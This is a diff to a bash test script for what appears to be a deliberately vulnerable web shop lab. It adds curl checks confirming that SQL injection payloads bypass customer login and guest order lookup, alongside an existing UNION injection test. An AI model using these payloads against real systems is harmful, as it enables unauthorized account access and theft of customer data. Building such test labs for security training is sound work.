@@ -5,7 +5,9 @@ BASE_URL="${BASE_URL:-http://127.0.0.1}"
 COOKIE_JAR="$(mktemp)"
 INJECTION_BODY="$(mktemp)"
 XML_FILE="$(mktemp --suffix=.xml)"
-trap 'rm -f "$COOKIE_JAR" "$INJECTION_BODY" "$XML_FILE"' EXIT
+CUSTOMER_COOKIE_JAR="$(mktemp)"
+BYPASS_COOKIE_JAR="$(mktemp)"
+trap 'rm -f "$COOKIE_JAR" "$INJECTION_BODY" "$XML_FILE" "$CUSTOMER_COOKIE_JAR" "$BYPASS_COOKIE_JAR"' EXIT
 
 echo 'Checking health endpoint'
 response="$(curl --fail --silent --show-error "$BASE_URL/health.php")"
@@ -37,6 +39,41 @@ union_payload="0 UNION SELECT 999, 'SQL Union Item', 'NS-UNION-01', 'Security', 
 union_response="$(curl --fail --silent --show-error --get --data-urlencode "id=$union_payload" "$BASE_URL/product.php")"
 printf '%s' "$union_response" | grep -Fq 'SQL Union Item'
 printf '%s' "$union_response" | grep -Fq 'UNION_INJECTION_CONFIRMED'
+
+echo 'Checking normal customer SQL sign-in'
+customer_login_status="$(curl --silent --show-error --output /dev/null --write-out '%{http_code}' \
+    --cookie-jar "$CUSTOMER_COOKIE_JAR" \
+    --data-urlencode 'email=taylor@example.test' \
+    --data-urlencode 'password=northstar2026' \
+    "$BASE_URL/account/login.php")"
+test "$customer_login_status" = "302"
+customer_dashboard="$(curl --fail --silent --show-error --cookie "$CUSTOMER_COOKIE_JAR" "$BASE_URL/account/index.php")"
+printf '%s' "$customer_dashboard" | grep -Fq 'NS-ORD-2026-1042'
+
+echo 'Checking legacy customer login SQL injection'
+bypass_login_status="$(curl --silent --show-error --output /dev/null --write-out '%{http_code}' \
+    --cookie-jar "$BYPASS_COOKIE_JAR" \
+    --data-urlencode 'email=unknown@example.test' \
+    --data-urlencode "password=') OR 1=1 -- -" \
+    "$BASE_URL/account/login.php")"
+test "$bypass_login_status" = "302"
+bypass_dashboard="$(curl --fail --silent --show-error --cookie "$BYPASS_COOKIE_JAR" "$BASE_URL/account/index.php")"
+printf '%s' "$bypass_dashboard" | grep -Fq 'Taylor Reed'
+
+echo 'Checking normal customer order lookup'
+normal_order_lookup="$(curl --fail --silent --show-error --get \
+    --data-urlencode 'order=NS-ORD-2026-1043' \
+    --data-urlencode 'email=morgan@example.test' \
+    "$BASE_URL/track-order.php")"
+printf '%s' "$normal_order_lookup" | grep -Fq 'Morgan Lee'
+
+echo 'Checking SQL injection bypass in guest order lookup'
+order_lookup_bypass="$(curl --fail --silent --show-error --get \
+    --data-urlencode 'order=NS-ORD-2026-9999' \
+    --data-urlencode "email=' OR '1'='1' -- -" \
+    "$BASE_URL/track-order.php")"
+printf '%s' "$order_lookup_bypass" | grep -Fq 'NS-ORD-2026-1042'
+printf '%s' "$order_lookup_bypass" | grep -Fq 'Taylor Reed'
 
 echo 'Checking public product specification download'
 public_spec="$(curl --fail --silent --show-error "$BASE_URL/product-files/public/NS-DOCK-08-spec.txt")"
